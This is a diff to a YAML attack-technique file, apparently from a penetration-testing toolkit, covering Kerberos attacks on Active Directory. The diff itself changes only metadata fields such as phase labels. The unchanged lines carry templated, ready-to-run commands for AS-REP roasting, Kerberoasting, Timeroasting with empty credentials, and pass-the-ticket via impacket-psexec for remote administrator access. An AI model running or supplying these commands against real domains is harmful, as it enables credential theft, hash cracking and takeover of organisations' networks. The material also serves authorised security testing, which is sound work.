@@ -1,5 +1,6 @@
 id: kerberos
 title: Kerberos Attacks (Port 88)
+kind: service
 category: network
 description: Comprehensive Active Directory Kerberos and Roasting attack methodology on port 88. Covers user enumeration (Kerbrute), AS-REP Roasting, Kerberoasting SPN accounts, Timeroasting (MS-SNTP), and Pass-the-Ticket.
 triggers:
@@ -36,7 +37,7 @@ techniques:
       - pre-auth
   - id: kerb-asreproast
     title: AS-REP Roasting (No Pre-Authentication Required)
-    phase: exploitation
+    phase: foothold
     purpose: Request TGT tickets for accounts with DONT_REQ_PREAUTH set; tickets contain crackable encrypted hashes that require ZERO credentials.
     commands:
       - cmd: impacket-GetNPUsers '{{DOMAIN|corp.local}}/' -usersfile users.txt -format hashcat -outputfile asrep.hashes -dc-ip {{TARGET}}
@@ -54,7 +55,7 @@ techniques:
       - asrep
   - id: kerb-roast-spn
     title: Kerberoasting (Extract Service Account TGS Hashes)
-    phase: exploitation
+    phase: foothold
     purpose: Query Service Principal Names (SPNs) registered in Active Directory and extract crackable TGS ticket hashes for service accounts (e.g. MSSQL, IIS, Backup).
     commands:
       - cmd: impacket-GetUserSPNs '{{DOMAIN|corp.local}}/{{USERNAME}}:{{PASSWORD}}' -dc-ip {{TARGET}} -request -outputfile kerberoast.hashes
@@ -74,7 +75,7 @@ techniques:
       - spn
   - id: kerb-timeroast
     title: Timeroasting (Extract MS-SNTP Hashes from W32Time)
-    phase: exploitation
+    phase: foothold
     purpose: Query Windows Time Service (W32Time) on the Domain Controller over UDP port 123 using RID ranges to extract crackable MS-SNTP MD5 authentication digests with zero initial credentials.
     commands:
       - cmd: nxc smb {{TARGET}} -u '' -p '' -M timeroast
@@ -97,7 +98,7 @@ techniques:
       - roasting
   - id: kerb-pass-the-ticket
     title: Pass-the-Ticket (TGT / TGS Injection)
-    phase: exploitation
+    phase: foothold
     purpose: Inject a captured `.ccache` or `.kirbi` Kerberos ticket into your current terminal session to execute remote commands without knowing the plaintext password.
     commands:
       - cmd: export KRB5CCNAME=administrator.ccache && impacket-psexec -k -no-pass {{DOMAIN|corp.local}}/administrator@{{TARGET}}
